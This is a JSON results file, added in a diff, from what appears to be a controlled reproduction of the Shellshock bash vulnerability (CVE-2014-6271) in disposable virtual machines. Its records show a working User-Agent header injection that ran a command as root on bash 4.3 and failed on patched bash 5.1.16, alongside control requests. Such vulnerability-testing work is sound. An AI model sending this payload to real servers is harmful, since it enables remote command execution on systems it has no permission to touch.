@@ -1,0 +1,259 @@
+{
+  "commit": "2fbea8d91902b908f6e0a9a0244794bf0d6c51fe",
+  "images": {
+    "bash-4.3-base": {
+      "root": "p5-bash-4.3-base-root.ext4",
+      "binary_sha256": "53847d128c40557cc591fff22b184bb5b7583f98fd57fbf2489aeff1d4d835f8",
+      "payload_count": 5
+    },
+    "bash-5.1.16": {
+      "root": "p5-bash-5.1.16-root.ext4",
+      "binary_sha256": "80ce4b80eb33caefed41b536a915bc08e4f9cb0ba1384735af70999b7120a6bf",
+      "payload_count": 5
+    }
+  },
+  "replaced_legs": {},
+  "scenarios": {
+    "P5VulnerableTests": true,
+    "P5ControlTests": true
+  },
+  "records": [
+    {
+      "scenario": "p5_positive_control",
+      "apps": [
+        {
+          "connections": 2,
+          "last": "POST /cgi-bin/sh HTTP/1.0\r\nContent-Length: 78\r\n\r\no=$(cat /etc/sovereign-image);printf \"Content-Type: text/plain\\r\\n\\r\\n%s\" \"$o\"",
+          "requests": 2
+        },
+        {
+          "connections": 2,
+          "last": "POST /cgi-bin/sh HTTP/1.0\r\nContent-Length: 78\r\n\r\no=$(cat /etc/sovereign-image);printf \"Content-Type: text/plain\\r\\n\\r\\n%s\" \"$o\"",
+          "requests": 2
+        }
+      ],
+      "ingresses": [
+        {
+          "principal": "alpha",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:34667",
+            "generation": "66967a800937eff8a7f237e864a49107"
+          },
+          "stats": {
+            "accepted": 2,
+            "rejected": 0,
+            "forwarded": 2,
+            "failed": 0,
+            "revoked": false
+          }
+        },
+        {
+          "principal": "beta",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:36323",
+            "generation": "dd915eb5ec1b0654f4c3bebe8915dbf9"
+          },
+          "stats": {
+            "accepted": 2,
+            "rejected": 0,
+            "forwarded": 2,
+            "failed": 0,
+            "revoked": false
+          }
+        }
+      ],
+      "gateway_requests": 0,
+      "management_configuration_unchanged": true,
+      "positive_control": true,
+      "note": "the P2-proven /cgi-bin/sh contract serves the marker; the same service carries the bash ScriptAlias leg",
+      "target_host": "127.0.0.1"
+    },
+    {
+      "scenario": "p5_cve_2014_6271_rce",
+      "apps": [
+        {
+          "connections": 7,
+          "last": "POST /cgi-bin/bash HTTP/1.0\r\nUser-Agent: () { :;}; /bin/sh -c id>/scratch/rce-sentinel\r\n\r\n",
+          "requests": 7
+        },
+        {
+          "connections": 7,
+          "last": "POST /cgi-bin/bash HTTP/1.0\r\nUser-Agent: () { :;}; /bin/sh -c id>/scratch/rce-sentinel\r\n\r\n",
+          "requests": 7
+        }
+      ],
+      "ingresses": [
+        {
+          "principal": "alpha",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:38773",
+            "generation": "5c56c1ec9ed80111799b80e164ea7773"
+          },
+          "stats": {
+            "accepted": 7,
+            "rejected": 0,
+            "forwarded": 7,
+            "failed": 0,
+            "revoked": false
+          }
+        },
+        {
+          "principal": "beta",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:33225",
+            "generation": "120065d359355424cfb712d78c938265"
+          },
+          "stats": {
+            "accepted": 7,
+            "rejected": 0,
+            "forwarded": 7,
+            "failed": 0,
+            "revoked": false
+          }
+        }
+      ],
+      "gateway_requests": 0,
+      "management_configuration_unchanged": true,
+      "exploit_result": "SUCCEEDED",
+      "evidence": [
+        {
+          "principal": "alpha",
+          "status": "HTTP/1.1 200 OK",
+          "sentinel_uid": "uid=0 gid=0\n",
+          "sh_observed_ua": "UA[UAX]",
+          "direct_bash": "Content-Type: text/plain\r\n\r\nsovereign minimal image experime"
+        },
+        {
+          "principal": "beta",
+          "status": "HTTP/1.1 200 OK",
+          "sentinel_uid": "uid=0 gid=0\n",
+          "sh_observed_ua": "UA[UAX]",
+          "direct_bash": "Content-Type: text/plain\r\n\r\nsovereign minimal image experime"
+        }
+      ],
+      "note": "bash env-import executes the injected command at interpreter startup (CVE-2014-6271); observed host-side via the control-channel sentinel; the CGI reply itself is not the oracle",
+      "target_host": "127.0.0.1"
+    },
+    {
+      "scenario": "p5_patched_control_no_reproduction",
+      "apps": [
+        {
+          "connections": 2,
+          "last": "POST /cgi-bin/bash HTTP/1.0\r\nUser-Agent: () { :;}; /bin/sh -c id>/scratch/rce-sentinel\r\n\r\n",
+          "requests": 2
+        },
+        {
+          "connections": 3,
+          "last": "POST /cgi-bin/bash HTTP/1.0\r\nUser-Agent: () { :;}; /bin/sh -c id>/scratch/rce-sentinel\r\n\r\n",
+          "requests": 3
+        }
+      ],
+      "ingresses": [
+        {
+          "principal": "alpha",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:41867",
+            "generation": "a11f9a9d39397b61ad7f7efa5c18513a"
+          },
+          "stats": {
+            "accepted": 2,
+            "rejected": 0,
+            "forwarded": 2,
+            "failed": 0,
+            "revoked": false
+          }
+        },
+        {
+          "principal": "beta",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:42283",
+            "generation": "b7662200a9f51eba77be514e7c05854a"
+          },
+          "stats": {
+            "accepted": 3,
+            "rejected": 0,
+            "forwarded": 3,
+            "failed": 0,
+            "revoked": false
+          }
+        }
+      ],
+      "gateway_requests": 0,
+      "management_configuration_unchanged": true,
+      "exploit_result": "FAILED",
+      "note": "identity claim holds: same bytes, no reproduction on bash-5.1.16",
+      "attempts": 2,
+      "evidence": [
+        {
+          "principal": "alpha",
+          "status": "HTTP/1.1 200 OK",
+          "sentinel_written": false
+        },
+        {
+          "principal": "beta",
+          "status": "HTTP/1.1 200 OK",
+          "sentinel_written": false
+        }
+      ],
+      "target_host": "127.0.0.1"
+    },
+    {
+      "scenario": "p5_control_positive",
+      "apps": [
+        {
+          "connections": 1,
+          "last": "POST /cgi-bin/sh HTTP/1.0\r\nContent-Length: 78\r\n\r\no=$(cat /etc/sovereign-image);printf \"Content-Type: text/plain\\r\\n\\r\\n%s\" \"$o\"",
+          "requests": 1
+        },
+        {
+          "connections": 0,
+          "last": "",
+          "requests": 0
+        }
+      ],
+      "ingresses": [
+        {
+          "principal": "alpha",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:41489",
+            "generation": "d875f2aa3d7783ace0f21efc174a076a"
+          },
+          "stats": {
+            "accepted": 1,
+            "rejected": 0,
+            "forwarded": 1,
+            "failed": 0,
+            "revoked": false
+          }
+        },
+        {
+          "principal": "beta",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:43299",
+            "generation": "db79ee584aefba928f078ee15336df34"
+          },
+          "stats": {
+            "accepted": 0,
+            "rejected": 0,
+            "forwarded": 0,
+            "failed": 0,
+            "revoked": false
+          }
+        }
+      ],
+      "gateway_requests": 0,
+      "management_configuration_unchanged": true,
+      "positive_control": true,
+      "target_host": "127.0.0.1"
+    }
+  ],
+  "scope": "controlled P5 reproduction in disposable KVM guests; no runtime authority and no production admission claim"
+}
